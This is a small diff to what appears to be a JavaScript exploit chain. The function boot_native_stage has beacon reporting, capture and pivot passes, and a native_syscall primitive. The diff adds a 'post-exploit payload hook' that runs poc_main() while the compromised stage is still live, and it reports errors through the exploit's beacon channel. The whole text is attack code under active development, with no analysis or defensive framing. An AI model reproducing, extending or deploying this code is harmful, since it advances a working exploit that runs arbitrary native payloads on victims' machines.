@@ -411,6 +411,18 @@ async function boot_native_stage(handoff) {
       flush_beacons();
     }
 
+    // Post-exploit payload hook. Runs from the same clean context the capture
+    // passes used, while the stage is still live, so native_syscall works here
+    // (it does not inside poc_run, which is re-entrant with the pivot pass).
+    if (typeof poc_main === 'function') {
+      try {
+        poc_main();
+      } catch (poc_main_error) {
+        beacon('POC', 'poc_main threw: ' + String((poc_main_error && poc_main_error.message) || poc_main_error).slice(0, 140));
+        flush_beacons();
+      }
+    }
+
     graph_snapshot = null;
     arw_handoff.properties_context.setLineDash(DASH);
     if (stage_set.delete(stage_face) !== true || stage_set.has(stage_face) === true) throw new Error('STAGE_FACE_DETACH');
